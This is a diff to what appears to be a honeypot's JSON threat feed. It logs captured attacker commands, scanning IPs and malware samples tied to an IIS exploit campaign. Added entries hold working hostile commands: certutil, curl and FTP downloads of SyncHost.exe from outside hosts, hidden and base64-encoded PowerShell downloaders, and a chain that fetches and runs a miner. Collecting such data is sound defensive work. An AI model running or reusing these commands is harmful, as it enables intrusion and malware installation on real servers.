@@ -4544,6 +4544,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "powershell -nop -w hidden -c \"Start-Process -FilePath 'C:\\Windows\\Temp\\SyncHost.exe' -WindowStyle Hidden\"",
+      "category": "other",
+      "times_seen": 24,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-23",
+      "answered_by": "canned"
+    },
+    {
       "command": "(wmic logicaldisk get name) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
       "category": "discovery",
       "times_seen": 23,
@@ -4652,15 +4661,6 @@
       "answered_by": "canned"
     },
     {
-      "command": "powershell -nop -w hidden -c \"Start-Process -FilePath 'C:\\Windows\\Temp\\SyncHost.exe' -WindowStyle Hidden\"",
-      "category": "other",
-      "times_seen": 12,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-17",
-      "last_seen": "2026-12-17",
-      "answered_by": "canned"
-    },
-    {
       "command": "(echo KH-APPPPOOLS \u0026 dir /b C:\\inetpub\\temp\\appPools 2\u003enul \u0026 echo KH-VHOSTS \u0026 dir /ad /b \"C:\\inetpub\\vhosts\" 2\u003enul \u0026 dir /ad /b \"C:\\vhosts\" 2\u003enul \u0026 dir /ad /b \"D:\\inetpub\\vhosts\" 2\u003enul \u0026 dir /ad /b \"D:\\vhosts\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
       "category": "discovery",
       "times_seen": 11,
@@ -4751,6 +4751,24 @@
       "answered_by": "canned"
     },
     {
+      "command": "certutil -urlcache -split -f http://ffokikll.cliudbet.com/sys/SyncHost.exe C:\\Windows\\Temp\\SyncHost.exe",
+      "category": "download",
+      "times_seen": 10,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-23",
+      "last_seen": "2026-12-23",
+      "answered_by": "canned"
+    },
+    {
+      "command": "curl.exe -s -L -o C:\\Windows\\Temp\\SyncHost.exe http://ffokikll.cliudbet.com/sys/SyncHost.exe",
+      "category": "download",
+      "times_seen": 10,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-23",
+      "last_seen": "2026-12-23",
+      "answered_by": "canned"
+    },
+    {
       "command": "(c\"e\"\"r\"\"t\"\"u\"\"t\"\"i\"\"l\" -\"u\"\"r\"\"l\"\"c\"\"a\"\"c\"\"h\"\"e\" -split -f https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/Chrome-2.exe \"C:\\Windows\\Temp\\Chrome-2.exe\" \u0026\u0026 cd /d \"C:\\Windows\\Temp\" \u0026\u0026 start \"\" /b \"Chrome-2.exe\" -start -c \"mkdir -p /tmp/system \u0026\u0026 cd /tmp/system \u0026\u0026 (command -v curl \u003e/dev/null 2\u003e\u00261 \u0026\u0026 curl -fL --retry 5 --connect-timeout 15 --max-time 300 -o lake https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/lake || wget -t 5 -T 30 -O lake https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/lake) \u0026\u0026 test -s lake \u0026\u0026 chmod 700 lake \u0026\u0026 exec sh ./lake\" \u003eNUL 2\u003e\u00261)",
       "category": "download",
       "times_seen": 9,
@@ -4838,6 +4856,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-15",
       "last_seen": "2026-12-15",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -nop -w hidden -enc dAByAHkAewBbAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0AGkAZgBpAGMAYQB0AGUAVgBhAGwAaQBkAGEAdABpAG8AbgBDAGEAbABsAGIAYQBjAGsAPQB7ACQAdAByAHUAZQB9AH0AYwBhAHQAYwBoAHsAfQA7AHQAcgB5AHsAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAA9ACgAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAAgAC0AYgBvAHIAIABbAE4AZQB0AC4AUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbABUAHkAcABlAF0AOgA6AFQAbABzADEAMgAgAC0AYgBvAHIAIABbAE4AZQB0AC4AUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbABUAHkAcABlAF0AOgA6AFQAbABzADEAMQApAH0AYwBhAHQAYwBoAHsAfQA7ACQAbwA9ACcAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQAZQBtAHAAXABTAHkAbgBjAEgAbwBzAHQALgBlAHgAZQAnADsAdAByAHkAewAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACcAaAB0AHQAcAA6AC8ALwBmAGYAbwBrAGkAawBsAGwALgBjAGwAaQB1AGQAYgBlAHQALgBjAG8AbQAvAHMAeQBzAC8AUwB5AG4AYwBIAG8AcwB0AC4AZQB4AGUAJwAsACQAbwApAH0AYwBhAHQAYwBoAHsAIAB0AHIAeQB7ACAAJABfAC4ARQB4AGMAZQBwAHQAaQBvAG4ALgBNAGUAcwBzAGEAZwBlACAAfAAgAE8AdQB0AC0ARgBpAGwAZQAgACcAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQAZQBtAHAAXABkAGwAXwBlAHIAcgAuAHQAeAB0ACcAIAAtAEEAcABwAGUAbgBkACAALQBFAG4AYwBvAGQAaQBuAGcAIABhAHMAYwBpAGkAIAB9AGMAYQB0AGMAaAB7AH0AIAB9ADsA",
+      "category": "other",
+      "times_seen": 8,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-23",
+      "last_seen": "2026-12-23",
       "answered_by": "canned"
     },
     {
@@ -5343,6 +5370,60 @@
       "first_seen": "2026-12-18",
       "last_seen": "2026-12-18",
       "answered_by": "canned"
+    },
+    {
+      "command": "powershell -nop -w hidden -c \"Start-Sleep -Seconds 180; Start-Process -FilePath 'C:\\Windows\\Temp\\SyncHost.exe' -WindowStyle Hidden\"",
+      "category": "other",
+      "times_seen": 4,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-23",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -nop -w hidden -c \"Start-Sleep -Seconds 20; Start-Process -FilePath 'C:\\Windows\\Temp\\SyncHost.exe' -WindowStyle Hidden\"",
+      "category": "other",
+      "times_seen": 4,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-23",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -nop -w hidden -c \"Start-Sleep -Seconds 45; Start-Process -FilePath 'C:\\Windows\\Temp\\SyncHost.exe' -WindowStyle Hidden\"",
+      "category": "other",
+      "times_seen": 4,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-23",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -nop -w hidden -c \"Start-Sleep -Seconds 8; Start-Process -FilePath 'C:\\Windows\\Temp\\SyncHost.exe' -WindowStyle Hidden\"",
+      "category": "other",
+      "times_seen": 4,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-23",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -nop -w hidden -c \"Start-Sleep -Seconds 90; Start-Process -FilePath 'C:\\Windows\\Temp\\SyncHost.exe' -WindowStyle Hidden\"",
+      "category": "other",
+      "times_seen": 4,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-23",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -nop -w hidden -enc JABuAD0AJwBTAHkAbgBjAEgAbwBzAHQALgBlAHgAZQAnADsAJAB3AD0AJwBDADoAXABpAG4AZQB0AHAAdQBiAFwAdwB3AHcAcgBvAG8AdAAnADsAdAByAHkAewAkAGEAPQAmACAAIgAkAGUAbgB2ADoAUwB5AHMAdABlAG0AUgBvAG8AdABcAFMAeQBzAHQAZQBtADMAMgBcAGkAbgBlAHQAcwByAHYAXABhAHAAcABjAG0AZAAuAGUAeABlACIAIABsAGkAcwB0ACAAdgBkAGkAcgAgAC8AdABlAHgAdAA6AHAAaAB5AHMAaQBjAGEAbABQAGEAdABoACAAMgA+ACQAbgB1AGwAbAA7AGYAbwByAGUAYQBjAGgAKAAkAHAAIABpAG4AIAAkAGEAKQB7ACQAcAA9ACQAcAAuAFQAcgBpAG0AKAApADsAaQBmACgAJABwACAALQBhAG4AZAAgACgAVABlAHMAdAAtAFAAYQB0AGgAIAAkAHAAKQApAHsAJAB3AD0AJABwADsAYgByAGUAYQBrAH0AfQB9AGMAYQB0AGMAaAB7AH0AOwAkAHcAPQAkAHcALgBUAHIAaQBtAEUAbgBkACgAJwBcACcAKQArACcAXABpAG0AYQBnAGUAcwAnADsAJABjAD0AQAAoACIAJABlAG4AdgA6AFQARQBNAFAAIgAsACIAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQARQBNAFAAIgAsACIAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAIgAsACIAQwA6AFwAUAByAG8AZwByAGEAbQBEAGEAdABhACIALAAiAEMAOgBcAGkAbgBlAHQAcAB1AGIAXAB3AHcAdwByAG8AbwB0ACIALAAiACQAZQBuAHYAOgBTAHkAcwB0AGUAbQBSAG8AbwB0AFwARgBvAG4AdABzAFwATQBpAGMAcgBvAHMAbwBmAHQAIgApADsAJABzAD0AJABuAHUAbABsADsAZgBvAHIAZQBhAGMAaAAoACQAZAAgAGkAbgAgACQAYwApAHsAJABmAD0ASgBvAGkAbgAtAFAAYQB0AGgAIAAkAGQAIAAkAG4AOwBpAGYAKAAoAFQAZQBzAHQALQBQAGEAdABoACAAJABmACkALQBhAG4AZAAoACgARwBlAHQALQBJAHQAZQBtACAAJABmACkALgBMAGUAbgBnAHQAaAAgAC0AZwB0ACAAMQAwADIANAAwACkAKQB7ACQAcwA9ACQAZgA7AGIAcgBlAGEAawB9AH0AOwBpAGYAKAAtAG4AbwB0ACAAJABzACkAewBmAG8AcgBlAGEAYwBoACgAJABkACAAaQBuACAAQAAoACIAQwA6AFwAaQBuAGUAdABwAHUAYgAiACwAIgBDADoAXAB4AGEAbQBwAHAAIgAsACIAQwA6AFwAcABoAHAAUwB0AHUAZAB5ACIAKQApAHsAaQBmACgAVABlAHMAdAAtAFAAYQB0AGgAIAAkAGQAKQB7ACQAZgA9AEcAZQB0AC0AQwBoAGkAbABkAEkAdABlAG0AIAAkAGQAIAAtAEYAaQBsAHQAZQByACAAJABuACAALQBSAGUAYwB1AHIAcwBlACAALQBFAHIAcgBvAHIAQQBjAHQAaQBvAG4AIABTAGkAbABlAG4AdABsAHkAQwBvAG4AdABpAG4AdQBlAHwAUwBlAGwAZQBjAHQAIAAtAEYAaQByAHMAdAAgADEAOwBpAGYAKAAkAGYAKQB7ACQAcwA9ACQAZgAuAEYAdQBsAGwATgBhAG0AZQA7AGIAcgBlAGEAawB9AH0AfQB9ADsAaQBmACgAJABzACkAewB0AHIAeQB7AGkAZgAoAC0AbgBvAHQAKABUAGUAcwB0AC0AUABhAHQAaAAgACQAdwApACkAewBOAGUAdwAtAEkAdABlAG0AIAAtAEkAdABlAG0AVAB5AHAAZQAgAEQAaQByAGUAYwB0AG8AcgB5ACAALQBQAGEAdABoACAAJAB3ACAALQBGAG8AcgBjAGUAfABPAHUAdAAtAE4AdQBsAGwAfQB9AGMAYQB0AGMAaAB7AH0AOwB0AHIAeQB7AEMAbwBwAHkALQBJAHQAZQBtACAAJABzACAAKABKAG8AaQBuAC0AUABhAHQAaAAgACQAdwAgACQAbgApACAALQBGAG8AcgBjAGUAfQBjAGEAdABjAGgAewB9ADsAdAByAHkAewBTAHQAYQByAHQALQBQAHIAbwBjAGUAcwBzACAAJABzACAALQBXAGkAbgBkAG8AdwBTAHQAeQBsAGUAIABIAGkAZABkAGUAbgB9AGMAYQB0AGMAaAB7AH0AfQA=",
+      "category": "other",
+      "times_seen": 4,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-23",
+      "answered_by": "llm"
     },
     {
       "command": "whoami 2\u003e\u00261",
@@ -9509,6 +9590,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(echo open au.cliudbet.com\u0026echo user 123 123\u0026echo passive\u0026echo binary\u0026echo get SyncHost.exe C:\\Windows\\Temp\\SyncHost.exe\u0026echo bye)\u003eC:\\Windows\\Temp\\ftp.txt \u0026 ftp -n -s:C:\\Windows\\Temp\\ftp.txt",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-23",
+      "last_seen": "2026-12-23",
       "answered_by": "canned"
     },
     {
@@ -43523,12 +43613,39 @@
       "answered_by": "llm"
     },
     {
+      "command": "cmd /c echo \u003choneypot\u003e \u003e C:\\Windows\\Temp\\pubip.txt",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-23",
+      "last_seen": "2026-12-23",
+      "answered_by": "canned"
+    },
+    {
+      "command": "cmd /c echo http://54.227.207.17/images/abc.txt \u003e C:\\Windows\\Temp\\sources.txt",
+      "category": "download",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-23",
+      "last_seen": "2026-12-23",
+      "answered_by": "canned"
+    },
+    {
       "command": "cmd /c echo https://87.237.225.248/images/abc.txt \u003e C:\\Windows\\Temp\\sources.txt",
       "category": "download",
       "times_seen": 2,
       "distinct_sources": 1,
       "first_seen": "2026-12-17",
       "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "cmd /c start \"\" \"C:\\Windows\\Temp\\SyncHost.exe\"",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-23",
+      "last_seen": "2026-12-23",
       "answered_by": "canned"
     },
     {
@@ -43566,60 +43683,6 @@
       "first_seen": "2026-12-15",
       "last_seen": "2026-12-15",
       "answered_by": "canned"
-    },
-    {
-      "command": "powershell -nop -w hidden -c \"Start-Sleep -Seconds 180; Start-Process -FilePath 'C:\\Windows\\Temp\\SyncHost.exe' -WindowStyle Hidden\"",
-      "category": "other",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-17",
-      "last_seen": "2026-12-17",
-      "answered_by": "canned"
-    },
-    {
-      "command": "powershell -nop -w hidden -c \"Start-Sleep -Seconds 20; Start-Process -FilePath 'C:\\Windows\\Temp\\SyncHost.exe' -WindowStyle Hidden\"",
-      "category": "other",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-17",
-      "last_seen": "2026-12-17",
-      "answered_by": "canned"
-    },
-    {
-      "command": "powershell -nop -w hidden -c \"Start-Sleep -Seconds 45; Start-Process -FilePath 'C:\\Windows\\Temp\\SyncHost.exe' -WindowStyle Hidden\"",
-      "category": "other",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-17",
-      "last_seen": "2026-12-17",
-      "answered_by": "canned"
-    },
-    {
-      "command": "powershell -nop -w hidden -c \"Start-Sleep -Seconds 8; Start-Process -FilePath 'C:\\Windows\\Temp\\SyncHost.exe' -WindowStyle Hidden\"",
-      "category": "other",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-17",
-      "last_seen": "2026-12-17",
-      "answered_by": "canned"
-    },
-    {
-      "command": "powershell -nop -w hidden -c \"Start-Sleep -Seconds 90; Start-Process -FilePath 'C:\\Windows\\Temp\\SyncHost.exe' -WindowStyle Hidden\"",
-      "category": "other",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-17",
-      "last_seen": "2026-12-17",
-      "answered_by": "canned"
-    },
-    {
-      "command": "powershell -nop -w hidden -enc JABuAD0AJwBTAHkAbgBjAEgAbwBzAHQALgBlAHgAZQAnADsAJAB3AD0AJwBDADoAXABpAG4AZQB0AHAAdQBiAFwAdwB3AHcAcgBvAG8AdAAnADsAdAByAHkAewAkAGEAPQAmACAAIgAkAGUAbgB2ADoAUwB5AHMAdABlAG0AUgBvAG8AdABcAFMAeQBzAHQAZQBtADMAMgBcAGkAbgBlAHQAcwByAHYAXABhAHAAcABjAG0AZAAuAGUAeABlACIAIABsAGkAcwB0ACAAdgBkAGkAcgAgAC8AdABlAHgAdAA6AHAAaAB5AHMAaQBjAGEAbABQAGEAdABoACAAMgA+ACQAbgB1AGwAbAA7AGYAbwByAGUAYQBjAGgAKAAkAHAAIABpAG4AIAAkAGEAKQB7ACQAcAA9ACQAcAAuAFQAcgBpAG0AKAApADsAaQBmACgAJABwACAALQBhAG4AZAAgACgAVABlAHMAdAAtAFAAYQB0AGgAIAAkAHAAKQApAHsAJAB3AD0AJABwADsAYgByAGUAYQBrAH0AfQB9AGMAYQB0AGMAaAB7AH0AOwAkAHcAPQAkAHcALgBUAHIAaQBtAEUAbgBkACgAJwBcACcAKQArACcAXABpAG0AYQBnAGUAcwAnADsAJABjAD0AQAAoACIAJABlAG4AdgA6AFQARQBNAFAAIgAsACIAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQARQBNAFAAIgAsACIAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAIgAsACIAQwA6AFwAUAByAG8AZwByAGEAbQBEAGEAdABhACIALAAiAEMAOgBcAGkAbgBlAHQAcAB1AGIAXAB3AHcAdwByAG8AbwB0ACIALAAiACQAZQBuAHYAOgBTAHkAcwB0AGUAbQBSAG8AbwB0AFwARgBvAG4AdABzAFwATQBpAGMAcgBvAHMAbwBmAHQAIgApADsAJABzAD0AJABuAHUAbABsADsAZgBvAHIAZQBhAGMAaAAoACQAZAAgAGkAbgAgACQAYwApAHsAJABmAD0ASgBvAGkAbgAtAFAAYQB0AGgAIAAkAGQAIAAkAG4AOwBpAGYAKAAoAFQAZQBzAHQALQBQAGEAdABoACAAJABmACkALQBhAG4AZAAoACgARwBlAHQALQBJAHQAZQBtACAAJABmACkALgBMAGUAbgBnAHQAaAAgAC0AZwB0ACAAMQAwADIANAAwACkAKQB7ACQAcwA9ACQAZgA7AGIAcgBlAGEAawB9AH0AOwBpAGYAKAAtAG4AbwB0ACAAJABzACkAewBmAG8AcgBlAGEAYwBoACgAJABkACAAaQBuACAAQAAoACIAQwA6AFwAaQBuAGUAdABwAHUAYgAiACwAIgBDADoAXAB4AGEAbQBwAHAAIgAsACIAQwA6AFwAcABoAHAAUwB0AHUAZAB5ACIAKQApAHsAaQBmACgAVABlAHMAdAAtAFAAYQB0AGgAIAAkAGQAKQB7ACQAZgA9AEcAZQB0AC0AQwBoAGkAbABkAEkAdABlAG0AIAAkAGQAIAAtAEYAaQBsAHQAZQByACAAJABuACAALQBSAGUAYwB1AHIAcwBlACAALQBFAHIAcgBvAHIAQQBjAHQAaQBvAG4AIABTAGkAbABlAG4AdABsAHkAQwBvAG4AdABpAG4AdQBlAHwAUwBlAGwAZQBjAHQAIAAtAEYAaQByAHMAdAAgADEAOwBpAGYAKAAkAGYAKQB7ACQAcwA9ACQAZgAuAEYAdQBsAGwATgBhAG0AZQA7AGIAcgBlAGEAawB9AH0AfQB9ADsAaQBmACgAJABzACkAewB0AHIAeQB7AGkAZgAoAC0AbgBvAHQAKABUAGUAcwB0AC0AUABhAHQAaAAgACQAdwApACkAewBOAGUAdwAtAEkAdABlAG0AIAAtAEkAdABlAG0AVAB5AHAAZQAgAEQAaQByAGUAYwB0AG8AcgB5ACAALQBQAGEAdABoACAAJAB3ACAALQBGAG8AcgBjAGUAfABPAHUAdAAtAE4AdQBsAGwAfQB9AGMAYQB0AGMAaAB7AH0AOwB0AHIAeQB7AEMAbwBwAHkALQBJAHQAZQBtACAAJABzACAAKABKAG8AaQBuAC0AUABhAHQAaAAgACQAdwAgACQAbgApACAALQBGAG8AcgBjAGUAfQBjAGEAdABjAGgAewB9ADsAdAByAHkAewBTAHQAYQByAHQALQBQAHIAbwBjAGUAcwBzACAAJABzACAALQBXAGkAbgBkAG8AdwBTAHQAeQBsAGUAIABIAGkAZABkAGUAbgB9AGMAYQB0AGMAaAB7AH0AfQA=",
-      "category": "other",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-17",
-      "last_seen": "2026-12-17",
-      "answered_by": "llm"
     },
     {
       "command": "powershell -nop -w hidden -enc dAByAHkAewBbAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0AGkAZgBpAGMAYQB0AGUAVgBhAGwAaQBkAGEAdABpAG8AbgBDAGEAbABsAGIAYQBjAGsAPQB7ACQAdAByAHUAZQB9AH0AYwBhAHQAYwBoAHsAfQA7AHQAcgB5AHsAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAA9ACgAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAAgAC0AYgBvAHIAIABbAE4AZQB0AC4AUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbABUAHkAcABlAF0AOgA6AFQAbABzADEAMgAgAC0AYgBvAHIAIABbAE4AZQB0AC4AUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbABUAHkAcABlAF0AOgA6AFQAbABzADEAMQApAH0AYwBhAHQAYwBoAHsAfQA7ACQAbwA9ACcAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQAZQBtAHAAXABTAHkAbgBjAEgAbwBzAHQALgBlAHgAZQAnADsAdAByAHkAewAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACcAaAB0AHQAcAA6AC8ALwA5ADIALgAyADUANQAuADIANAA3AC4AMQA3AC8AaQBtAGEAZwBlAHMALwBTAHkAbgBjAEgAbwBzAHQALgBlAHgAZQAnACwAJABvACkAfQBjAGEAdABjAGgAewAgAHQAcgB5AHsAIAAkAF8ALgBFAHgAYwBlAHAAdABpAG8AbgAuAE0AZQBzAHMAYQBnAGUAIAB8ACAATwB1AHQALQBGAGkAbABlACAAJwBDADoAXABXAGkAbgBkAG8AdwBzAFwAVABlAG0AcABcAGQAbABfAGUAcgByAC4AdAB4AHQAJwAgAC0AQQBwAHAAZQBuAGQAIAAtAEUAbgBjAG8AZABpAG4AZwAgAGEAcwBjAGkAaQAgAH0AYwBhAHQAYwBoAHsAfQAgAH0AOwBpAGYAKAAoAFQAZQBzAHQALQBQAGEAdABoACAAJABvACkAIAAtAGEAbgBkACAAKAAoAEcAZQB0AC0ASQB0AGUAbQAgACQAbwApAC4ATABlAG4AZwB0AGgAIAAtAGcAdAAgADEAMAAyADQAMAApACkAewBTAHQAYQByAHQALQBQAHIAbwBjAGUAcwBzACAAJABvAH0A",
@@ -48192,7 +48255,7 @@
       "ip": "128.14.224.248",
       "first_seen": "2026-12-19",
       "last_seen": "2026-12-23",
-      "requests": 3382,
+      "requests": 3438,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
@@ -48527,7 +48590,7 @@
       "ip": "146.70.117.62",
       "first_seen": "2026-12-19",
       "last_seen": "2026-12-23",
-      "requests": 19554,
+      "requests": 19559,
       "kind": "exploit",
       "user_agents": [
         "nemesiis-cve-2026-142748-poc"
@@ -50782,7 +50845,7 @@
       "ip": "2.27.12.86",
       "first_seen": "2026-12-21",
       "last_seen": "2026-12-23",
-      "requests": 1438,
+      "requests": 1468,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"
@@ -51962,6 +52025,17 @@
       "source": "observed"
     },
     {
+      "ip": "54.227.207.17",
+      "first_seen": "2026-12-23",
+      "last_seen": "2026-12-23",
+      "requests": 74,
+      "kind": "exploit",
+      "user_agents": [
+        "curl/8.5.0"
+      ],
+      "source": "observed"
+    },
+    {
       "ip": "54.36.62.45",
       "first_seen": "2026-12-13",
       "last_seen": "2026-12-13",
@@ -52556,7 +52630,7 @@
       "ip": "92.255.57.7",
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-23",
-      "requests": 3,
+      "requests": 63,
       "kind": "exploit",
       "user_agents": [
         "nemesiis-cve-2026-142748-poc"
@@ -52906,17 +52980,6 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "30d8a30a0a9606cf7b4813eed6ed7f7e031b899718f608194a0a90364caeff8f",
-      "file_name": "Chrome-2.exe",
-      "type": "executable",
-      "size": 7793746,
-      "url": "https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/Chrome-2.exe",
-      "virustotal": "19/53",
-      "sandbox_report": "https://tria.ge/261213-tcv5bafz9r",
-      "family": "xmrig",
-      "delivered_by": "NemesIIS"
-    },
-    {
       "sha256": "ecd9d40e1e5c688c10058c0ca0a08cf1e6678084813683032d29e869341c2f51",
       "file_name": "Chrome-2.exe",
       "type": "executable",
@@ -52924,6 +52987,17 @@
       "url": "https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/Chrome-2.exe",
       "virustotal": "18/69",
       "sandbox_report": "https://tria.ge/261212-1324wazt8j",
+      "family": "xmrig",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "30d8a30a0a9606cf7b4813eed6ed7f7e031b899718f608194a0a90364caeff8f",
+      "file_name": "Chrome-2.exe",
+      "type": "executable",
+      "size": 7793746,
+      "url": "https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/Chrome-2.exe",
+      "virustotal": "19/53",
+      "sandbox_report": "https://tria.ge/261213-tcv5bafz9r",
       "family": "xmrig",
       "delivered_by": "NemesIIS"
     },
@@ -52948,6 +53022,16 @@
       "delivered_by": "NemesIIS"
     },
     {
+      "sha256": "487fb9113d11a7fb17c9c44373ffa338536c4a8a414788525466f8933454bada",
+      "file_name": "SyncHost.exe",
+      "type": "executable",
+      "size": 587808,
+      "url": "http://ffokikll.cliudbet.com/sys/SyncHost.exe",
+      "virustotal": "46/65",
+      "sandbox_report": "https://tria.ge/261220-b1spzsdh52",
+      "delivered_by": "NemesIIS"
+    },
+    {
       "sha256": "a06f1571a87ad9aa3137a203e9d9a1f76167dd7c7ac705f80123192b6367f7f9",
       "file_name": "a06f1571a87ad9aa.bin",
       "type": "executable",
@@ -52962,14 +53046,6 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "75309fbc8536c1c4b110ce29c15bcb1d1e18e17ad056318974d4661b9660a78b",
-      "file_name": "agent.exe",
-      "type": "executable",
-      "size": 15872,
-      "url": "http://2.27.12.86:8090/file/agent.exe",
-      "delivered_by": "NemesIIS"
-    },
-    {
       "sha256": "3632dd55db74367e2a7ca8b6c7fb0e3a09cd5c962df26a0399627ade59476e6d",
       "file_name": "agent.exe",
       "type": "executable",
@@ -52977,6 +53053,14 @@
       "url": "http://136.243.47.235/agent.exe",
       "virustotal": "13/60",
       "sandbox_report": "https://tria.ge/261221-xsq23say6v",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "75309fbc8536c1c4b110ce29c15bcb1d1e18e17ad056318974d4661b9660a78b",
+      "file_name": "agent.exe",
+      "type": "executable",
+      "size": 15872,
+      "url": "http://2.27.12.86:8090/file/agent.exe",
       "delivered_by": "NemesIIS"
     },
     {
@@ -52994,13 +53078,12 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "0f56c703e9b7ddeb90646927bac05a5c6d95308c8e13b88e5d4f4b572423e036",
+      "sha256": "4a9a55ad0ab9e5332fda9a28f118039b7379a778408b69d57281d2f08ccdab6a",
       "file_name": "c2.ashx",
-      "type": "executable",
-      "size": 347648,
-      "virustotal": "57/69",
-      "sandbox_report": "https://tria.ge/261215-a8khxaew2p",
-      "family": "juicypotato",
+      "type": "script",
+      "size": 8295,
+      "virustotal": "10/60",
+      "sandbox_report": "https://tria.ge/261216-ft619aec72",
       "delivered_by": "NemesIIS"
     },
     {
@@ -53014,12 +53097,13 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "4a9a55ad0ab9e5332fda9a28f118039b7379a778408b69d57281d2f08ccdab6a",
+      "sha256": "0f56c703e9b7ddeb90646927bac05a5c6d95308c8e13b88e5d4f4b572423e036",
       "file_name": "c2.ashx",
-      "type": "script",
-      "size": 8295,
-      "virustotal": "10/60",
-      "sandbox_report": "https://tria.ge/261216-ft619aec72",
+      "type": "executable",
+      "size": 347648,
+      "virustotal": "57/69",
